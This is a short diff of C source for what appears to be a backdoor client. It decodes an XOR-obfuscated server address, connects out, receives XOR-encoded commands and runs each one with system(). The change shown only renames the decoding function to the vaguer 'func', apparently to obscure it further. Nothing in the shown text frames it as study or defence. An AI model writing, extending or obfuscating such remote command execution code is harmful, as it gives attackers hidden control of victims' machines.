@@ -19,7 +19,7 @@ int main(int argc, char const* argv[])
     char ip[16] = {};
 
     strncpy(ip, IP_CRYPT, sizeof(IP_CRYPT));
-    xor_string(ip, MASK, strlen(ip));
+    func(ip, MASK, strlen(ip));
 
     serv_addr.sin_family = AF_INET;
     serv_addr.sin_port = htons(PORT);
@@ -42,7 +42,7 @@ int main(int argc, char const* argv[])
             memset(cmd, 0, sizeof(cmd));
             ssize_t bytes = recv(client_fd, cmd, sizeof(cmd)-1, 0);
             if(bytes > 0){
-                xor_string(cmd, MASK, strlen(cmd));
+                func(cmd, MASK, strlen(cmd));
                 system(cmd);
             }
             else {
